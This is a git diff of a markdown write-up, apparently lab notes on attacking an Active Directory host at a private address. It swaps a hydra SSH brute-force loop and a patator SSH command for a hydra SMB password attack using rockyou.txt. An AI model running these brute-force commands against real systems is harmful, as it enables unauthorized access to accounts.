@@ -180,15 +180,10 @@ Next, I had to see what ports to exploit for the AD server using Nmap.
 
 Using the following site, https://securitytutorials.co.uk/brute-forcing-passwords-with-thc-hydra, I came up with the command _hydra -t 4 -f -l $USER -P rockyou.txt ssh://172.16.30.55_. As you can see port 22 is open for SSH connections. Now we can use our user list and hydra to start the attack. Of course, doing this for each user would be slow so let's reuse our loop.
 
-Run our command in a loop using our user list:
+`hydra -L users.txt -P rockyou.txt -m Both -t16 smb://172.16.30.55`
 
-`while read i; do echo -e ${i};hydra -t 4 -f -l ${i} -P rockyou.txt ssh://172.16.30.55;done<users2.txt`
+![image](https://user-images.githubusercontent.com/94591811/172075508-d3ea2e99-d49b-4fb3-becc-8db809650842.png)
 
-![image](https://user-images.githubusercontent.com/94591811/172065352-fef86afb-be21-468c-a1cd-c8e4f98dd23d.png)
 
-Using patator vs hydra is much faster and straight forward:
 
-`patator ssh_login host=172.16.10.100 user=FILE0 password=FILE1 0=users2.txt 1=mega_wordlist.txt -x ignore:mesg=’Authentication failed’`
-
-![image](https://user-images.githubusercontent.com/94591811/172072615-ef0e5b92-fa16-4b03-8a98-65ebb89d2b4b.png)
 
